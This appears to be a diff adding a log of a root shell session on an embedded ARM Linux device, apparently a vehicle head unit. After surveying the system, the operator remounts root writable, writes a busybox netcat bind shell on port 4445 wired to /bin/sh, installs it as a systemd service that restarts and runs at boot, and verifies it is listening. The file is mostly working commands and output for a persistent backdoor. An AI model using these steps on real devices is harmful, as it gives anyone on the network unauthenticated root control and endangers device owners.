@@ -1,0 +1,171 @@
+===> id
+uid=0(root) gid=0(root)
+
+===> uname -a
+Linux dra7xx-evm 4.4.84-00466-g29fd8b0-dirty #1 SMP PREEMPT Wed Sep 30 17:16:30 CST 2020 armv7l GNU/Linux
+
+===> cat /proc/cmdline
+console=none,115200n8 init=/usr/lib/systemd/systemd kdbus quiet vram=16M root=/dev/mmcblk0p11 ro rootfstype=ext4 rootwait panel= hb_on=1 androidboot.serialno=<redacted> updatefw=
+
+===> mount -o remount,rw /
+
+===> df -h
+Filesystem                Size      Used Available Use% Mounted on
+/dev/root                 1.9G    863.1M      1.1G  44% /
+devtmpfs                  1.6G         0      1.6G   0% /dev
+tmpfs                    50.0M    520.0K     49.5M   1% /run
+tmpfs                     1.7G    264.0K      1.7G   0% /dev/shm
+tmpfs                     1.7G         0      1.7G   0% /sys/fs/cgroup
+tmpfs                   100.0M     32.0K    100.0M   0% /tmp
+/dev/mmcblk0p15           3.9G      2.3G      1.6G  58% /data
+/dev/mmcblk0p19          45.2M     19.1M     25.1M  43% /keyinfo
+/dev/mmcblk0app           1.9G    611.9M      1.3G  31% /usr/app
+/dev/mmcblk0p15           3.9G      2.3G      1.6G  58% /etc/machine-id
+/dev/mmcblk0p20          28.6G     13.1G     15.6G  46% /map
+tmpfs                    50.0M    520.0K     49.5M   1% /storage
+tmpfs                    50.0M    520.0K     49.5M   1% /storage
+/dev/mmcblk0p19          45.2M     19.1M     25.1M  43% /etc/passwd
+/dev/fuse                 3.9G      2.3G      1.6G  58% /run/mount/runtime/default/emulated
+/dev/fuse                 3.9G      2.3G      1.6G  58% /storage/emulated
+/dev/fuse                 3.9G      2.3G      1.6G  58% /run/mount/runtime/read/emulated
+/dev/fuse                 3.9G      2.3G      1.6G  58% /run/mount/runtime/write/emulated
+/dev/mmcblk0p17           3.9G      9.4M      3.8G   0% /cache
+/dev/mmcblk0p18           4.8G      1.5G      3.3G  32% /speech
+/dev/mmcblk0p16           7.7G    839.5M      6.9G  11% /private
+tmpfs                   128.0M    208.0K    127.8M   0% /data/mnt/tmp/race/database
+
+===> ls /etc/systemd/system
+accident.service
+adbd.service
+alarm.service
+amt.service
+arserver.service
+banner.service
+basic.target.wants
+bootmisc.service
+busybox-udhcpc.service
+checkroot.service
+cmns.service
+contextagentengined.service
+datamanagerd.service
+dbus-1.service
+devicetreemanagerd.service
+devpts.service
+getty.target.wants
+graphical.target.wants
+hostname.service
+hwclock.service
+jsaot.service
+location.service
+logctl.service
+loggerd.service
+loggerd_read.socket
+loggerd_write.socket
+maintenance.path
+maintenance.service
+mountall.service
+mountmap.service
+mountnfs.service
+mpd.service
+multi-user.target.wants
+networking.service
+nfscommon.service
+nfsserver.service
+pagemanagerd.service
+pagemanagerd.socket
+permission.service
+propertyd.service
+providermanagerd.service
+pvr.service
+readahead.service
+restinit.service
+rmnologin.service
+secd.service
+seed.service
+seed.socket
+sgd.service
+sockets.target.wants
+syncmanagerd.service
+sysfs.service
+sysinit.target.wants
+syslog.busybox.service
+systemservice.service
+tksd.service
+tyid.service
+udev-trigger-post.service
+urandom.service
+usbload.service
+uuid.service
+weston.service
+windowmanagerd.service
+
+===> printf '%s\n' '#!/bin/sh' 'while true; do' '  rm -f /tmp/p5' '  mkfifo /tmp/p5' '  cat /tmp/p5 | /bin/sh | /bin/busybox nc -l -p 4445 >/tmp/p5' '  sleep 1' 'done' > /etc/rootshell.sh
+
+===> chmod +x /etc/rootshell.sh
+
+===> cat /etc/rootshell.sh
+#!/bin/sh
+while true; do
+  rm -f /tmp/p5
+  mkfifo /tmp/p5
+  cat /tmp/p5 | /bin/sh | /bin/busybox nc -l -p 4445 >/tmp/p5
+  sleep 1
+done
+
+===> printf '%s\n' '[Unit]' 'Description=root shell on 4445' 'After=network.target' '' '[Service]' 'ExecStart=/bin/sh /etc/rootshell.sh' 'Restart=always' 'RestartSec=2' '' '[Install]' 'WantedBy=multi-user.target' > /etc/systemd/system/rootshell.service
+
+===> cat /etc/systemd/system/rootshell.service
+[Unit]
+Description=root shell on 4445
+After=network.target
+
+[Service]
+ExecStart=/bin/sh /etc/rootshell.sh
+Restart=always
+RestartSec=2
+
+[Install]
+WantedBy=multi-user.target
+
+===> systemctl daemon-reload
+
+===> systemctl enable rootshell.service
+
+===> systemctl start rootshell.service
+
+===> sleep 2
+
+===> netstat -ltn
+Active Internet connections (only servers)
+Proto Recv-Q Send-Q Local Address           Foreign Address         State       
+tcp        0      0 0.0.0.0:50001           0.0.0.0:*               LISTEN      
+tcp        0      0 0.0.0.0:8883            0.0.0.0:*               LISTEN      
+tcp        0      0 0.0.0.0:53              0.0.0.0:*               LISTEN      
+tcp        0      0 0.0.0.0:22              0.0.0.0:*               LISTEN      
+tcp        0      0 127.0.0.1:8088          0.0.0.0:*               LISTEN      
+tcp        0      0 0.0.0.0:6969            0.0.0.0:*               LISTEN      
+tcp        0      0 127.0.0.1:6010          0.0.0.0:*               LISTEN      
+tcp        0      0 0.0.0.0:8123            0.0.0.0:*               LISTEN      
+tcp        0      0 127.0.0.1:1883          0.0.0.0:*               LISTEN      
+tcp        0      0 0.0.0.0:4445            0.0.0.0:*               LISTEN      
+tcp        0      0 0.0.0.0:3490            0.0.0.0:*               LISTEN      
+tcp        0      0 127.0.0.1:50050         0.0.0.0:*               LISTEN      
+tcp        0      0 127.0.0.1:10053         0.0.0.0:*               LISTEN      
+tcp        0      0 0.0.0.0:5000            0.0.0.0:*               LISTEN      
+tcp        0      0 127.0.0.1:4713          0.0.0.0:*               LISTEN      
+
+===> ls -l /etc/rootshell.sh /etc/systemd/system/rootshell.service
+-rwxr-xr-x    1 root             root                   135 Dec 14 19:02 /etc/rootshell.sh
+-rw-r--r--    1 root             root                   172 Dec 14 19:02 /etc/systemd/system/rootshell.service
+
+===> systemctl status rootshell.service
+● rootshell.service - root shell on 4445
+   Loaded: loaded (/etc/systemd/system/rootshell.service; enabled; vendor preset: enabled)
+   Active: active (running) since Mon 2026-12-14 19:02:39 CST; 17s ago
+ Main PID: 2442 (sh)
+   CGroup: /system.slice/rootshell.service
+           ├─2442 /bin/sh /etc/rootshell.sh
+           ├─2446 cat /tmp/p5
+           ├─2447 /bin/sh
+           └─2448 /bin/busybox nc -l -p 4445
+
